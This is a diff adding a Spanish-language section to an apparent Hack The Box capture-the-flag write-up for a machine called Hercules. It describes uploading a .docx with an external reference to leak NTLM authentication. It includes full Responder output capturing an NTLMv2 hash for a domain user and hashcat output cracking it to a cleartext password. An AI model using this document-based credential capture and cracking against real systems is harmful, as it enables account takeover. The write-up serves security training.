@@ -900,3 +900,178 @@ A partir de la información obtenida, se confeccionó un ticket de autenticació
 
 <img src="assets/27.png">
 
+<p align="center"><strong><u>Authentication as Natalie</u></strong></p>
+
+Tras la obtención de un contexto de autenticación asociado al rol Web Administrators, se retomó el análisis de la funcionalidad de carga de archivos disponible en el apartado de gestión de formularios. A diferencia de las comprobaciones realizadas con la identidad inicialmente comprometida, las nuevas solicitudes generaban respuestas distintas, lo que evidenciaba una modificación en el tratamiento de las operaciones de carga como consecuencia del cambio de contexto de autorización.
+
+La evaluación preliminar permitió identificar restricciones sobre los formatos de archivo admitidos por la aplicación. En particular, los intentos de incorporar recursos con extensiones .txt y .png fueron rechazados, comportamiento compatible con la existencia de una política de validación orientada a limitar la recepción de archivos a determinadas tipologías documentales.
+
+Considerando que la funcionalidad estaba destinada a la presentación de informes, se planteó la posibilidad de que el sistema aceptase formatos ofimáticos convencionales. Esta hipótesis quedó corroborada mediante la utilización de un documento con extensión .docx, cuya carga fue admitida satisfactoriamente.
+
+<img src="assets/29.png">
+
+La aceptación de documentos ofimáticos introducía una superficie de análisis adicional, particularmente relevante por la posibilidad de que determinados formatos incorporasen referencias a recursos externos susceptibles de ser procesadas durante su apertura, inspección o tratamiento automatizado. En consecuencia, se preparó un documento de prueba con una referencia externa controlada, orientada a determinar si el procesamiento del archivo podía inducir comunicaciones salientes desde la infraestructura evaluada hacia un sistema bajo supervisión del equipo auditor.
+
+<img src="assets/30.png">
+
+Para observar las posibles interacciones de autenticación asociadas a dichas comunicaciones, se utilizó Responder, herramienta que permite registrar determinados intercambios de autenticación realizados mediante protocolos compatibles con NTLM. Tras incorporar el documento al apartado de presentación de informes, se constató una conexión entrante hacia el sistema de observación aproximadamente un minuto después de completarse la carga. La interacción permitió obtener material de autenticación correspondiente a un intercambio NTLM de desafío-respuesta, evidenciando que el tratamiento del documento había desencadenado una comunicación con implicaciones para la protección de las credenciales.
+
+```text
+┌──(usuario㉿kali)-[~/HTB/Hercules/content]
+└─$ sudo responder -I tun0 -v
+                                         __
+  .----.-----.-----.-----.-----.-----.--|  |.-----.----.
+  |   _|  -__|__ --|  _  |  _  |     |  _  ||  -__|   _|
+  |__| |_____|_____|   __|_____|__|__|_____||_____|__|
+                   |__|
+
+
+[*] Tips jar:
+    USDT -> 0xCc98c1D3b8cd9b717b5257827102940e4E17A19A
+    BTC  -> bc1q9360jedhhmps5vpl3u05vyg4jryrl52dmazz49
+
+[+] Poisoners:
+    LLMNR                      [ON]
+    NBT-NS                     [ON]
+    MDNS                       [ON]
+    DNS                        [ON]
+    DHCP                       [OFF]
+    DHCPv6                     [OFF]
+
+[+] Servers:
+    HTTP server                [ON]
+    HTTPS server               [ON]
+    WPAD proxy                 [OFF]
+    Auth proxy                 [OFF]
+    SMB server                 [ON]
+    Kerberos server            [ON]
+    SQL server                 [ON]
+    FTP server                 [ON]
+    IMAP server                [ON]
+    POP3 server                [ON]
+    SMTP server                [ON]
+    DNS server                 [ON]
+    LDAP server                [ON]
+    MQTT server                [ON]
+    RDP server                 [ON]
+    DCE-RPC server             [ON]
+    WinRM server               [ON]
+    SNMP server                [ON]
+
+[+] HTTP Options:
+    Always serving EXE         [OFF]
+    Serving EXE                [OFF]
+    Serving HTML               [OFF]
+    Upstream Proxy             [OFF]
+
+[+] Poisoning Options:
+    Analyze Mode               [OFF]
+    Force WPAD auth            [OFF]
+    Force Basic Auth           [OFF]
+    Force LM downgrade         [OFF]
+    Force ESS downgrade        [OFF]
+
+[+] Generic Options:
+    Responder NIC              [tun0]
+    Responder IP               [10.10.1X.XX]
+    Responder IPv6             [fe80::a0b1:c234:5678:d9e1]
+    Challenge set              [random]
+    Don't Respond To Names     ['ISATAP', 'ISATAP.LOCAL']
+    Don't Respond To MDNS TLD  ['_DOSVC']
+    TTL for poisoned response  [default]
+
+[+] Current Session Variables:
+    Responder Machine Name     [WIN-JPCXEPJYNGX]
+    Responder Domain Name      [C22A.LOCAL]
+    Responder DCE-RPC Port     [46541]
+
+[*] Version: Responder 3.2.2.0
+[*] Author: Laurent Gaffie, <lgaffie@secorizon.com>
+
+[+] Listening for events...
+
+[SMB] NTLMv2-SSP Client   : 10.129.242.196
+[SMB] NTLMv2-SSP Username : HERCULES\natalie.a
+[SMB] NTLMv2-SSP Hash     : natalie.a::HERCULES:76fd19141178352e:FD3C38CB7B182496A006E2E4DBEB1FB7:0101000000000000803984189495DD01C2A7CEB0FF27DBCE0000000002000800430032003200410001001E00570049004E002D004A00500043005800450050004A0059004E004700580004003400570049004E002D004A00500043005800450050004A0059004E00470058002E0043003200320041002E004C004F00430041004C000300140043003200320041002E004C004F00430041004C000500140043003200320041002E004C004F00430041004C0007000800803984189495DD0106000400020000000800300030000000000000000000000000200000D1FF2BE3561602FB070221BC694A2F1E861507EF3C6E1EBF6854AE1FE3949B010A001000000000000000000000000000000000000900200063006900660073002F00310030002E00310030002E00310034002E00330037000000000000000000
+```
+
+Este comportamiento resultaba especialmente significativo porque demostraba que la aceptación de archivos no constituía una operación necesariamente aislada del contexto de autenticación del sistema. La interacción observada ponía de manifiesto la posibilidad de que el procesamiento de contenido documental provocase solicitudes de autenticación hacia recursos externos, con la consiguiente exposición de información susceptible de ser utilizada en ataques posteriores contra las identidades involucradas.
+
+Una vez recuperado el material de autenticación, se procedió a su análisis mediante Hashcat, con el propósito de evaluar la resistencia del secreto subyacente frente a procedimientos de recuperación de contraseñas sin conexión. Esta fase permitió trasladar la investigación desde la identificación de un comportamiento inseguro en el procesamiento documental hacia la valoración del riesgo asociado a la exposición de intercambios criptográficos de autenticación.
+
+```text
+┌──(usuario㉿kali)-[~/HTB/Hercules/content]
+└─$  hashcat -a 0 hash /usr/share/wordlists/rockyou.txt
+hashcat (v8.0.0) starting in autodetect mode
+
+OpenCL API (OpenCL 3.0 PoCL 7.1+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 21.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+
+OpenCL API (OpenCL 3.0 LINUX) - Platform #2 [Intel(R) Corporation]
+==================================================================
+* Device #02: Intel(R) Core(TM) i7-14700F, 4846/9757 MB (2439 MB allocatable), 4MCU
+
+Hash-mode was not specified with -m. Attempting to auto-detect hash mode.
+The following mode was auto-detected as the only one matching your input hash:
+
+5600 | NetNTLMv2 | Network Protocol
+
+NOTE: Auto-detect is best effort. The correct hash-mode is NOT guaranteed!
+Do NOT report auto-detect issues unless you are certain of the hash type.
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+
+Dictionary cache built:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344392
+* Bytes.....: 139921507
+* Speed.....: 4984 MiB/s
+* Runtime...: 0.03s
+
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 15 bits, 32768 entries, 0x00007fff mask, 131072 bytes
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Hardware monitoring interface not found on your system.
+Watchdog: Temperature abort trigger disabled.
+
+Host memory allocated for this attack: 514 MB (5539 MB free)
+
+NATALIE.A::HERCULES:76fd19141178352e:fd3c38cb7b182496a006e2e4dbeb1fb7:0101000000000000803984189495dd01c2a7ceb0ff27dbce0000000002000800430032003200410001001e00570049004e002d004a00500043005800450050004a0059004e004700580004003400570049004e002d004a00500043005800450050004a0059004e00470058002e0043003200320041002e004c004f00430041004c000300140043003200320041002e004c004f00430041004c000500140043003200320041002e004c004f00430041004c0007000800803984189495dd0106000400020000000800300030000000000000000000000000200000d1ff2be3561602fb070221bc694a2f1e861507ef3c6e1ebf6854ae1fe3949b010a001000000000000000000000000000000000000900200063006900660073002f00310030002e00310030002e00310034002e00330037000000000000000000:Prettyprincess123!
+                                                                                      
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 5600 (NetNTLMv2)
+Hash.Target......: NATALIE.A::HERCULES:76fd19141178352e:fd3c38cb7b1824...000000
+Time.Started.....: Sat Dec 26 23:53:48 2026 (4 secs)
+Time.Estimated...: Sat Dec 26 23:53:52 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: Feed (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#02........:  2638.9 kH/s (1.36ms) @ Accel:1024 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 10719232/14344392 (74.73%)
+Rejected.........: 0/10719232 (0.00%)
+Restore.Point....: 10715136/14344392 (74.70%)
+Restore.Sub......: #02:0/0
+Candidate.Engine.: Host Generator + PCIe
+Candidates.#02...: Q11200329 -> Pre123
+
+Started: Sat Dec 26 23:53:43 2026
+Stopped: Sat Dec 26 23:53:52 2026
+```
+
